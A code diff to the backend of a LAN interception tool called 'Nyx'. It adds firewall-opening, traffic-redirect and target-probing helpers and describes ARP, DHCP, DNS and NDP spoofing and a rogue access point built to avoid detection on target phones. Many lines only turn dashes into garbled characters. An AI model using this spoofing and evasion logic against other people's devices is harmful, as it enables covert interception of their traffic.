@@ -61,7 +61,7 @@ _wifi_ap_manager = None
 # race the engine and kill the freshly restarted proxy (bind 8080 conflict).
 _mitm_start_lock = asyncio.Lock()
 
-# "auto" mode: DHCP first (stealth — no "suspicious activity" alert), with an
+# "auto" mode: DHCP first (stealth â€” no "suspicious activity" alert), with an
 # automatic ARP fallback when DHCP clearly is not converting. Two triggers:
 #  - no DISCOVER at all within the grace period (the target never reconnects
 #    and never asks for a lease) -> ARP;
@@ -150,6 +150,159 @@ async def shutdown_mitm():
     logger.info("MITM resources released")
 
 
+def _is_admin() -> bool:
+    try:
+        if platform.system().lower() == "windows":
+            import ctypes
+            return ctypes.windll.shell32.IsUserAnAdmin() != 0
+        return os.geteuid() == 0
+    except Exception as e:
+        logger.warning("Failed to check admin status: %s", e)
+        return False
+
+
+def _ensure_windows_firewall(port: int, protocol: str = "TCP", rule_prefix: str = "Nyx Proxy") -> bool:
+    """Open a port for LAN devices if Windows Firewall would block it.
+
+    Windows Firewall silently drops inbound connections on public/private
+    profiles to ports that aren't explicitly allowed â€” the #1 reason a phone
+    on the same Wi-Fi "sees" the proxy but nothing is ever intercepted.
+    """
+    if platform.system().lower() != "windows":
+        return True
+    rule_name = f"{rule_prefix} {protocol} {port}"
+    try:
+        check = subprocess.run(
+            ["netsh", "advfirewall", "firewall", "show", "rule", f"name={rule_name}"],
+            capture_output=True, text=True, timeout=20,
+        )
+        # Rule may not exist â€” query by name only finds it if present.
+        if f"Rule Name:\n{rule_name}".replace("\0", "") in check.stdout or rule_name in check.stdout:
+            logger.info("Firewall rule '%s' already present", rule_name)
+            return True
+        result = subprocess.run(
+            [
+                "netsh", "advfirewall", "firewall", "add", "rule",
+                f"name={rule_name}",
+                "dir=in", "action=allow", "protocol=" + protocol, f"localport={port}",
+                "profile=any", "enable=yes",
+            ],
+            capture_output=True, text=True, timeout=30,
+        )
+        if result.returncode == 0:
+            logger.info("Added firewall rule '%s' (port %d)", rule_name, port)
+            return True
+        logger.warning("Firewall rule failed (rc=%d): %s", result.returncode, result.stderr.strip()[:200])
+        return False
+    except Exception as e:
+        logger.warning("Firewall rule error: %s", e)
+        return False
+
+
+def _remove_windows_firewall(proxy_port: int, protocol: str = "TCP", rule_prefix: str = "Nyx Proxy"):
+    if platform.system().lower() != "windows":
+        return
+    rule_name = f"{rule_prefix} {protocol} {proxy_port}"
+    try:
+        subprocess.run(
+            ["netsh", "advfirewall", "firewall", "delete", "rule", f"name={rule_name}"],
+            capture_output=True, text=True, timeout=20,
+        )
+        logger.info("Removed firewall rule '%s'", rule_name)
+    except Exception as e:
+        logger.warning("Firewall rule removal error: %s", e)
+
+
+def _exec_admin_redirect(proxy_port: int, enable: bool) -> list[str]:
+    cmds = setup_transparent_redirect(proxy_port, enable)
+    if not _is_admin():
+        return cmds
+    executed = []
+    for cmd in cmds:
+        try:
+            sys_platform = platform.system().lower()
+            if sys_platform == "linux" and (cmd.startswith("iptables") or cmd.startswith("sysctl")):
+                subprocess.run(cmd.split(), check=True, capture_output=True)
+                executed.append(cmd)
+            elif sys_platform == "darwin":
+                _exec_darwin_redirect(cmd)
+                executed.append(cmd)
+        except subprocess.CalledProcessError as e:
+            logger.warning("Redirect command failed (may already be set): %s -> %s", cmd, e)
+        except FileNotFoundError:
+            # The redirect tool is not installed in this environment (e.g. a
+            # slim container without iptables). That is a capability gap, not
+            # a crash: surface it as a clear, actionable error instead of a
+            # bare 500 from the route.
+            raise RuntimeError(
+                "Transparent redirect is unavailable: the system tool "
+                f"'{cmd.split()[0]}' is not installed. Run Nyx on the host "
+                "with administrator rights, or use Stealth Mode (configure "
+                "the target's proxy manually)."
+            ) from None
+    return executed
+
+
+def _exec_darwin_redirect(cmd: str) -> None:
+    """Execute a macOS redirect command without shell=True.
+
+    The old code used ``shell=True`` for pipe commands like
+    ``echo 'rule' | pfctl -ef -``. We now pipe the rule text directly into
+    pfctl's stdin via subprocess, which is both injection-safe and shell-free.
+    """
+    if "|" in cmd:
+        # Pipe command: decompose into left (echo/producer) and right (consumer)
+        left_str, right_str = cmd.split("|", 1)
+        left_str = left_str.strip()
+        right_str = right_str.strip()
+        if left_str.startswith("echo "):
+            # ``echo 'rule text'`` â†’ extract the rule and feed it to pfctl stdin
+            rule_text = left_str[5:].strip("\"'")
+            subprocess.run(
+                right_str.split(), input=rule_text.encode(),
+                check=True, capture_output=True,
+            )
+        else:
+            p1 = subprocess.run(left_str.split(), capture_output=True, check=True)
+            subprocess.run(right_str.split(), input=p1.stdout, check=True, capture_output=True)
+    else:
+        subprocess.run(cmd.split(), check=True, capture_output=True)
+
+
+def _probe_one_target(ip: str, timeout: float = 1.0) -> str | None:
+    """Probe a single target; returns the IP if it did NOT respond."""
+    try:
+        if is_ipv6(ip):
+            # IPv6: ICMPv6 echo via scapy (Neighbor Solicitation is
+            # already handled by the NDP spoofer at runtime).
+            from scapy.all import ICMPv6EchoRequest, IPv6, sr1
+            clean = ip.split("%")[0]
+            reply = sr1(IPv6(dst=clean) / ICMPv6EchoRequest(), timeout=timeout, verbose=0)
+            return ip if reply is None else None
+        from scapy.all import ARP, Ether, srp
+        ans, _ = srp(Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=ip), timeout=timeout, verbose=0)
+        return ip if not ans else None
+    except Exception as e:
+        logger.debug("Reachability probe failed for %s: %s", ip, e)
+        return ip
+
+
+async def _probe_target_reachability(target_ips: list[str]) -> list[str]:
+    """Best-effort client-isolation check (AP isolation / client isolation).
+
+    Probes each target in PARALLEL with ARP who-has (IPv4) or ICMPv6 echo
+    (IPv6); if a target answers none of the probes it may be isolated from us
+    by the AP â€” which would make ARP/NDP spoofing useless. Returns the list
+    of targets that did NOT respond. False positives are possible (sleeping
+    device, firewall dropping probes), hence the result is surfaced as a
+    warning, not a hard failure.
+    """
+    results = await asyncio.gather(
+        *(asyncio.to_thread(_probe_one_target, ip) for ip in target_ips)
+    )
+    return [ip for ip in results if ip]
+
+
 class MITMStartRequest(BaseModel):
     target_ips: list[str]
     gateway_ip: str | None = None
@@ -168,7 +321,7 @@ class MITMStartRequest(BaseModel):
     # modern phones). Defaults to reactive for target-only poisoning.
     arp_mode: str = "reactive"
     # "wifi-ap" turns the machine into a rogue access point: the target
-    # connects to us and we ARE the gateway — zero spoofing, zero detection.
+    # connects to us and we ARE the gateway â€” zero spoofing, zero detection.
     enable_wifi_ap: bool = False
     wifi_ap_ssid: str = Field(default="Nyx", min_length=1, max_length=32)
     wifi_ap_passphrase: str = Field(default="nyxmitm2026", min_length=8, max_length=63)
@@ -246,20 +399,20 @@ async def _start_dhcp_spoofing(real_gateway_ip: str | None, target_ips: list[str
 
     ``target_ips`` are resolved to MACs asynchronously: only those devices are
     ever DHCPNAKed (the "kick" that forces a renewing phone back to a fresh
-    DISCOVER) — other devices' renewals are left untouched.
+    DISCOVER) â€” other devices' renewals are left untouched.
     """
     local_ip = _get_local_ip()
     if not local_ip or local_ip == "127.0.0.1":
-        logger.warning("No LAN IP detected — cannot run DHCP spoofing")
+        logger.warning("No LAN IP detected â€” cannot run DHCP spoofing")
         return None
-    # DNS must point at the REAL router (or a public resolver) — pointing it
+    # DNS must point at the REAL router (or a public resolver) â€” pointing it
     # at Nyx's own IP would blackhole DNS since Nyx does not serve DNS on 53.
     dns_ip = real_gateway_ip or await asyncio.to_thread(ARPSpoofer._detect_gateway) or "8.8.8.8"
-    # detect_subnet_mask runs subprocesses (ipconfig/ip/ifconfig) — off the
+    # detect_subnet_mask runs subprocesses (ipconfig/ip/ifconfig) â€” off the
     # event loop so the /start request doesn't stall on it.
     mask = await asyncio.to_thread(detect_subnet_mask, local_ip)
     # Windows Firewall may silently drop the target's DISCOVER (inbound UDP
-    # broadcast to 67) — without a rule the rogue server never sees a request.
+    # broadcast to 67) â€” without a rule the rogue server never sees a request.
     if platform.system().lower() == "windows":
         _ensure_windows_firewall(67, protocol="UDP", rule_prefix="Nyx DHCP")
     target_macs: set[str] = set()
@@ -341,7 +494,7 @@ async def _dhcp_fallback_watcher(
             continue
         if dhcp_spoofer.lease_requests > 0:
             logger.info(
-                "DHCP lease accepted by target (server_id=us) — staying DHCP-only "
+                "DHCP lease accepted by target (server_id=us) â€” staying DHCP-only "
                 "(stealth, no ARP needed)"
             )
             return
@@ -352,7 +505,7 @@ async def _dhcp_fallback_watcher(
             reason = f"OFFER sent but no lease request within {grace_race_lost:.0f}s (router won the race)"
         else:
             continue
-        logger.info("DHCP did not convert (%s) — starting ARP fallback", reason)
+        logger.info("DHCP did not convert (%s) â€” starting ARP fallback", reason)
         try:
             spoofer = await _make_arp_spoofer(target_v4, req)
         except Exception as e:
@@ -462,16 +615,16 @@ async def _mitm_start_locked(req: MITMStartRequest):
             detail=(
                 "MITM interception requires Administrator (Windows) or root "
                 "(Linux/macOS): raw sockets plus port redirection. Launch Nyx "
-                "elevated, or use Stealth Mode — set the target's proxy to "
+                "elevated, or use Stealth Mode â€” set the target's proxy to "
                 f"this machine's IP and port {_engine.port if _engine else 8080} "
-                "— which does not need elevated privileges."
+                "â€” which does not need elevated privileges."
             ),
         )
     logger.info("Running with admin privileges")
 
     if _engine.mode != "transparent":
         # switch_to_transparent() stops/restarts the proxy and busy-waits on
-        # the proxy thread — run it off the event loop so the API/UI does not
+        # the proxy thread â€” run it off the event loop so the API/UI does not
         # freeze for seconds during MITM start.
         ok, msg = await asyncio.to_thread(_engine.switch_to_transparent)
         if not ok:
@@ -485,14 +638,14 @@ async def _mitm_start_locked(req: MITMStartRequest):
         # the transport is torn down, so the engine's startup-time flag is
         # stale and must not be trusted. Without a working transport, ARP/DNS
         # spoofing would redirect the target's traffic to this machine and
-        # then drop it (nobody listens on 80/443) — a silent blackhole that
+        # then drop it (nobody listens on 80/443) â€” a silent blackhole that
         # looks like "Nyx is blocking the internet". So we refuse to start
         # spoofing when the transparent transport is not available.
         transport_ready = start_transparent_transport(TRANSPARENT_PORT)
         _engine.transport_ready = transport_ready
         if not transport_ready:
             logger.warning(
-                "WinDivert transparent transport NOT ready — refusing to start "
+                "WinDivert transparent transport NOT ready â€” refusing to start "
                 "spoofing (would blackhole targets)."
             )
             # Transactional: roll back any partially-applied transport so a
@@ -527,14 +680,14 @@ async def _mitm_start_locked(req: MITMStartRequest):
                 ),
             )
         _redirect_active = True
-        logger.info("WinDivert transparent transport ready — port redirection active")
+        logger.info("WinDivert transparent transport ready â€” port redirection active")
         firewall_ok = False
         for p in {_engine.port, TRANSPARENT_PORT}:
             if _ensure_windows_firewall(p):
                 firewall_ok = True
         if not firewall_ok:
             warnings.append(
-                "Could not add Windows Firewall rule for the proxy port — "
+                "Could not add Windows Firewall rule for the proxy port â€” "
                 "the target device may not reach the proxy. Launch Nyx as "
                 "Administrator or allow the port manually."
             )
@@ -544,11 +697,11 @@ async def _mitm_start_locked(req: MITMStartRequest):
             # Same blackhole protection as Windows: if iptables (Linux) or
             # pfctl (macOS) failed to set up the port redirection, ARP/DNS
             # spoofing would redirect the target's traffic to this machine
-            # and then drop it — a silent blackhole that looks like "Nyx is
+            # and then drop it â€” a silent blackhole that looks like "Nyx is
             # blocking the internet". Refuse to start spoofing instead.
             sys_platform = platform.system().lower()
             logger.warning(
-                "Port redirect setup failed on %s — refusing to start spoofing "
+                "Port redirect setup failed on %s â€” refusing to start spoofing "
                 "(would blackhole targets).",
                 sys_platform,
             )
@@ -573,7 +726,7 @@ async def _mitm_start_locked(req: MITMStartRequest):
     target_v4 = [ip for ip in req.target_ips if not is_ipv6(ip)]
     target_v6 = [ip for ip in req.target_ips if is_ipv6(ip)]
 
-    # Point 4 — client/AP isolation probe: if a target doesn't answer ARP
+    # Point 4 â€” client/AP isolation probe: if a target doesn't answer ARP
     # (and ICMP), the router may have client isolation enabled, which would
     # make ARP/NDP spoofing useless. Report it early instead of silently
     # failing. Best-effort only: a sleeping device or a reachable-but-muted
@@ -587,20 +740,20 @@ async def _mitm_start_locked(req: MITMStartRequest):
                 timeout=max(4.0, len(probe_ips) + 2.0),
             )
         except asyncio.TimeoutError:
-            logger.warning("AP isolation probe timed out — skipping check")
+            logger.warning("AP isolation probe timed out â€” skipping check")
         except Exception as e:
             logger.debug("AP isolation probe failed: %s", e)
     if unreachable_targets:
         warnings.append(
-            "Target(s) %s did not respond to ARP/ICMP — the AP may have "
+            "Target(s) %s did not respond to ARP/ICMP â€” the AP may have "
             "client isolation enabled, which would break ARP-based spoofing "
             "(DHCP spoofing is unaffected). Check the router settings."
             % ", ".join(unreachable_targets)
         )
 
-    # ── WiFi AP mode (rogue access point) ──────────────────────────────
+    # â”€â”€ WiFi AP mode (rogue access point) â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
     # The ultimate bypass: the target connects to OUR SSID, we ARE the
-    # gateway/DHCP, so no ARP/NDP/DHCP spoofing is needed — nothing for
+    # gateway/DHCP, so no ARP/NDP/DHCP spoofing is needed â€” nothing for
     # Android/Samsung to detect. Optional, requires driver support.
     wifi_ap_manager = None
     if req.enable_wifi_ap:
@@ -652,7 +805,7 @@ async def _mitm_start_locked(req: MITMStartRequest):
                         ),
                     )
                 warnings.append(
-                    "DHCP spoofing could not start — falling back to ARP "
+                    "DHCP spoofing could not start â€” falling back to ARP "
                     "spoofing (may trigger a 'suspicious network' alert on the target)."
                 )
                 use_dhcp = False
@@ -661,7 +814,7 @@ async def _mitm_start_locked(req: MITMStartRequest):
                 _dhcp_started_ts = time.time()
                 if spoof_method == "auto":
                     warnings.append(
-                        "Auto mode: trying DHCP first (stealth — no 'suspicious "
+                        "Auto mode: trying DHCP first (stealth â€” no 'suspicious "
                         "activity' alert). If the target does not request a "
                         "lease within ~20s, Nyx falls back to ARP automatically."
                     )
@@ -676,18 +829,18 @@ async def _mitm_start_locked(req: MITMStartRequest):
         # flows target -> Nyx -> gateway while the gateway's own cache is
         # left untouched. Poisoning the gateway cache too (bidirectional)
         # is what routers and phones detect as "suspicious network activity"
-        # and can get Nyx quarantined — and it is never needed for
+        # and can get Nyx quarantined â€” and it is never needed for
         # interception. It is only offered as an explicit opt-in.
         if req.spoof_gateway_cache:
             warnings.append(
                 "Gateway-cache spoofing (bidirectional) is enabled by the "
-                "user — this is more detectable and can get Nyx quarantined "
+                "user â€” this is more detectable and can get Nyx quarantined "
                 "by the router."
             )
 
         if not use_dhcp:
             # Explicit ARP mode, or DHCP failed to bind (auto). ARP starts
-            # immediately — interception is guaranteed for already-connected
+            # immediately â€” interception is guaranteed for already-connected
             # devices.
             try:
                 spoofer = await _make_arp_spoofer(target_v4, req)
@@ -719,7 +872,7 @@ async def _mitm_start_locked(req: MITMStartRequest):
             _ndp_spoofer = None
             raise HTTPException(500, detail=f"NDP spoofing failed: {e}")
         warnings.append(
-            "IPv6 targets are forwarded but not decrypted — the transparent "
+            "IPv6 targets are forwarded but not decrypted â€” the transparent "
             "proxy currently intercepts IPv4 only (IPv6 traffic is relayed, not blackholed)."
         )
     elif req.enable_ndp_spoof:
@@ -731,13 +884,13 @@ async def _mitm_start_locked(req: MITMStartRequest):
         # spoof_ip must be OUR local IP so targets resolve domains to us.
         # NOTE: resolving to Nyx's own IP routes the target's traffic at the
         # local host, which bypasses the transparent capture on some platforms
-        # — hence it is OFF by default and warned about when forced.
+        # â€” hence it is OFF by default and warned about when forced.
         _dns_spoofer = DNSSpoofer(spoof_ip=local_ip, target_ips=target_v4 or target_v6)
         try:
             await _dns_spoofer.start()
             dns_active = True
             warnings.append(
-                "DNS spoofing resolves domains to Nyx's IP — ensure the "
+                "DNS spoofing resolves domains to Nyx's IP â€” ensure the "
                 "transparent proxy captures locally-destined traffic, or the "
                 "target will lose connectivity."
             )
@@ -772,7 +925,7 @@ async def _mitm_start_locked(req: MITMStartRequest):
     if _ndp_spoofer is not None:
         spoof_desc.append(f"NDP spoofing {_ndp_spoofer.gateway_ip6 or 'gw?'} <-> {target_v6 or '(no IPv6 targets)'}")
     # Point at the CA portal (bound to 0.0.0.0) so LAN targets can actually
-    # reach the install page — the main API binds to 127.0.0.1 and is not
+    # reach the install page â€” the main API binds to 127.0.0.1 and is not
     # reachable from the target device. The portal itself is started at
     # backend startup (always reachable): targets install/remove the CA
     # out-of-band (scan the QR / open the URL from the target device).
@@ -793,7 +946,7 @@ async def _mitm_start_locked(req: MITMStartRequest):
 
     # Route all captured traffic into the dedicated MITM session. The
     # frontend switches the active session to this ID when start returns, so
-    # the Proxy tab always shows intercepted traffic — no matter what session
+    # the Proxy tab always shows intercepted traffic â€” no matter what session
     # was persisted in the UI before (the cause of "MITM traffic never
     # appears": UI on Test_session, proxy stamping Default Session).
     _engine.current_session_id = MITM_SESSION_ID
@@ -802,7 +955,7 @@ async def _mitm_start_locked(req: MITMStartRequest):
     _mitm_session_started_ts = datetime.now(timezone.utc).replace(tzinfo=None)
 
     # Target-scoped packet feed (MITM page "Packets" view). Auto-started with
-    # the session, auto-stopped with it; failure here NEVER fails the MITM —
+    # the session, auto-stopped with it; failure here NEVER fails the MITM â€”
     # the feed is a passive view and its status carries the error instead.
     from modules.network.mitm_feed import start_feed
     await start_feed(set(req.target_ips), gateway_ip=req.gateway_ip)
@@ -863,7 +1016,7 @@ async def mitm_stop():
         _spoofer = None
 
     if _redirect_active:
-        # Disable the redirect using the real transparent port —
+        # Disable the redirect using the real transparent port â€”
         # setup_transparent_redirect keys its rules off the port, so passing 0
         # would build nonsensical commands.
         if _engine is not None:
@@ -913,7 +1066,7 @@ def _activity_for_targets(engine) -> list[dict]:
     return activity_for_targets(engine, _spoofer, _ndp_spoofer, _dhcp_spoofer)
 
 
-# ── QUIC + UDP policy control (the WinDivert layer) ──────────────────────────
+# â”€â”€ QUIC + UDP policy control (the WinDivert layer) â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 
 
 class QuicModeRequest(BaseModel):
@@ -992,7 +1145,7 @@ async def mitm_status():
 
 
 def _packet_feed_status() -> dict:
-    """Feed status for the /status payload — never raises."""
+    """Feed status for the /status payload â€” never raises."""
     try:
         from modules.network.mitm_feed import feed_status
         return feed_status()
@@ -1019,7 +1172,7 @@ async def mitm_packets(limit: int = 120):
 async def mitm_packet_detail(seq: int):
     """Wireshark-style dissection of one feed packet (layer tree + hexdump).
 
-    Same payload shape as GET /api/network/packets/{seq} — the UI renders the
+    Same payload shape as GET /api/network/packets/{seq} â€” the UI renders the
     identical modal. 404 when the feed is off or the seq left the bounded
     buffer (400 packets).
     """
